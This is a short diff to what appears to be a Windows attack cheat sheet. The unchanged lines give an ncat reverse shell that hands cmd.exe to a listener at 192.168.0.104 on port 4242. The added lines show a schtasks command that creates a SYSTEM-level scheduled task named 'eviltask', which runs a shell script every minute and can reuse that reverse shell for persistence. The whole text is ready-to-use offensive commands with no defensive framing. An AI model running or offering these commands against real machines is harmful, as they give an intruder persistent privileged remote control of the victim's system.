@@ -9,7 +9,9 @@ CMD SHELL
 ncat.exe 192.168.0.104 4242 -e cmd
 (generic listener: nc -lvnp 4242)
 
----
+RUN CMD SCRIPT EVERY MINUTE 
+schtasks /create /sc minute /mo 1 /tn "eviltask" /tr C:\tools\shell.cmd /ru "SYSTEM"
+(the cmd script can use the CMD shell format above this one)
 
 RUNNING a CMD command in POWERSHELL
 cmd.exe /c "<command"
